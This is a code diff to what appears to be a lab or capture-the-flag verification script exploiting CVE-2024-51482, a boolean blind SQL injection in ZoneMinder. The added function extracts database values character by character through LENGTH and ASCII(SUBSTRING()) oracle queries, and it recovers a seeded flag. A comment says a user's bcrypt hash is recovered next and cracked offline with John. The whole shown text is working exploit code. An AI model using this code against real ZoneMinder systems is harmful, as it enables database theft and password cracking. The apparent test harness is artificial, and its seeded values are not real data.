@@ -131,16 +131,61 @@ def main() -> None:
         raise SystemExit(
             f"ZoneMinder boolean oracle mismatch: true={true_status}, false={false_status}"
         )
+   def extract_sql_value(expression: str, max_length: int = 128) -> str:
+        low, high = 1, max_length
 
-    flag_status = boolean_status(f"{FLAG_QUERY} = '{WEB_FLAG}'")
-    not_flag_status = boolean_status(f"{FLAG_QUERY} <> '{WEB_FLAG}'")
-    if flag_status != true_status or not_flag_status != false_status:
+        # Binary-search the length of the SQL value.
+        while low < high:
+            middle = (low + high) // 2
+            status = boolean_status(f"LENGTH({expression}) > {middle}")
+
+            if status == true_status:
+                low = middle + 1
+            elif status == false_status:
+                high = middle
+            else:
+                raise SystemExit(f"Unexpected SQLi length oracle status: {status}")
+
+        value_length = low
+
+        if value_length <= 0 or value_length > max_length:
+            raise SystemExit(f"Unexpected SQLi value length: {value_length}")
+
+        # Recover each character using ASCII(SUBSTRING()).
+        characters = []
+
+        for position in range(1, value_length + 1):
+            low, high = 32, 126
+
+            while low < high:
+                middle = (low + high) // 2
+
+                status = boolean_status(
+                    f"ASCII(SUBSTRING({expression},{position},1)) > {middle}"
+                )
+
+                if status == true_status:
+                    low = middle + 1
+                elif status == false_status:
+                    high = middle
+                else:
+                    raise SystemExit(
+                        f"Unexpected SQLi character oracle status at position {position}: {status}"
+                    )
+
+            characters.append(chr(low))
+
+        return "".join(characters)
+    extracted_web_flag = extract_sql_value(FLAG_QUERY)
+
+    if extracted_web_flag != WEB_FLAG:
         raise SystemExit(
-            "CVE-2024-51482 could not extract the seeded Web Flag through the boolean oracle: "
-            f"flag={flag_status}, not_flag={not_flag_status}"
+            "CVE-2024-51482 returned a Web Flag that differs from the Flag Manifest: "
+            f"{extracted_web_flag!r}"
         )
 
-    print("CVE-2024-51482 boolean SQLi extracted the Web Flag: PASS")
+    print(f"WEB_FLAG={extracted_web_flag}")
+    print("CVE-2024-51482 boolean SQLi extracted the Web Flag character by character: PASS")
 
     # Recover the mark bcrypt hash through the same authenticated boolean oracle.
     # The hash is cracked offline by John using the pinned RockYou-10 subset.
